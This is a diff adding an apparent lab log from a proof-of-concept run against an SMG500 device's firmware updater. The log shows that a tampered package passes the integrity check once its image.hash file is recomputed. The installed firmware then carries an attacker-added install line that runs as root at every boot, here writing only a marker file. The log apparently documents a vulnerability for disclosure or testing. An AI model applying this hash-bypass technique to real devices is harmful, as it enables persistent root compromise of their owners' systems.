@@ -1,0 +1,52 @@
+@@ hook: pid 1 uid 0 on Linux 4.4.52 aarch64
+@@ === lab state before the update (vendor system fully booted) ===
+/dev/mmcblk0p1 on /boot type ext4 (rw,relatime,data=ordered)
+/dev/mmcblk0p2 on /tmp/fs type ext4 (rw,relatime,data=ordered)
+/dev/mmcblk0p3 on /tmp/fs_upd type ext4 (rw,relatime,data=ordered)
+/dev/mmcblk0p4 on /tmp/disk type ext4 (rw,relatime,data=ordered)
+ls: /boot/image: No such file or directory
+crw-r--r--    1 root     root      231,   0 Jan  1  1970 [1;35m/dev/smg500[0m
+f7eff79622604aacd1168e813ea6a96f  /usr/local/scripts/test_firmware
+00ed9b5c4e732eeb3b768c8e33c6b851  /tmp/fs/install
+@@ === case 1 (control): tampered package, vendor image.hash kept ===
+/usr/local/scripts/test_firmware: Start firmware test...
+Bad Hash
+@@ case 1 exit code: 3
+ls: /tmp/firmware: No such file or directory
+ls: /boot/image: No such file or directory
+@@ === case 2 (attack): same tampered package, image.hash recomputed by the attacker ===
+252f0e4addb4c549c0f9e40f9d7d5708  /tmp/firmware/firmware.tar.gz
+/usr/local/scripts/test_firmware: Start firmware test...
+Hash correct
+Check firmware version...
+Save Kernel. Please wait...
+Save DevTree. Please wait...
+Save Ramdisk. Please wait...
+Save Filesystem. Please wait...
+Save Filesystem-upd. Please wait...
+Firmware installed
+Please reboot
+@@ case 2 exit code: 0
+@@ === lab state after the update ===
+total 38732
+-rw-r--r--    1 root     root           111 Mar  3 16:45 [0;0mbuildinfo[0m
+-rw-r--r--    1 root     root         27770 Mar  3 16:45 [0;0msmg500_devtree[0m
+-rw-r--r--    1 root     root      26118771 Mar  3 16:45 [0;0msmg500_initrd[0m
+-rwxr-xr-x    1 root     root      13506560 Mar  3 16:45 [1;32msmg500_kernel[0m
+BOARD_NAME=smg500
+SOFTTYPE=sip
+BUILD=3.20.5.4900
+TIMESTAMP=2023-03-03 16:44:38
+
+PATCHED_BY=attacker-B09-29-PoC
+0737abd26111f8222921d2043461428d  /boot/image/smg500_kernel
+f1d677d44cd0cbef20cec1fd4db40a3c  /boot/image/smg500_initrd
+6bcd2e557a4498eaa4d5832f012d58ae  /boot/image/smg500_devtree
+#!/bin/sh
+
+# >>> B09-29 PoC: added by the attacker; runs as root at every boot via /etc/init.d/rc.params
+echo "uid=$(id -u) origin=attacker-fs-install" > /tmp/disk/ATTACKER_MARKER
+# <<<
+#
+68f622ef298dfaa017f22e0537263a2f  /tmp/fs/install
+@@ === reboot -f, exactly what the vendor callers do after a successful install ===
